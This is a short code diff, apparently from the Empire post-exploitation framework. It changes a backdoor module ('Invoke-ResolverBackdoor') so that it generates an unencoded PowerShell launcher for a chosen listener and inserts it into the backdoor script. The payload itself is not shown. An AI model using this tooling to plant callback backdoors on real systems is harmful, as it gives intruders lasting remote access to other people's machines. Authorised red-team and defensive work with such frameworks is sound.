@@ -60,15 +60,12 @@ Invoke-ResolverBackdoor"""
             # not a valid listener, return nothing for the script
             raise ModuleValidationException("Invalid listener: " + listener_name)
 
-        # set the listener value for the launcher
-        stager = context.main_menu.stagertemplatesv2.new_instance("multi_launcher")
-        stager.options["Listener"]["Value"] = listener_name
-        stager.options["Base64"]["Value"] = False
+        # build the (unencoded) launcher for the listener
+        stager_code = context.main_menu.stagergenv2.generate_launcher(
+            listener_name, language="powershell", encode=False
+        )
 
-        # and generate the code
-        stager_code = stager.generate()
-
-        if stager_code == "":
+        if not stager_code:
             raise ModuleValidationException("Error creating stager")
         script = script.replace("REPLACE_LAUNCHER", stager_code)
 
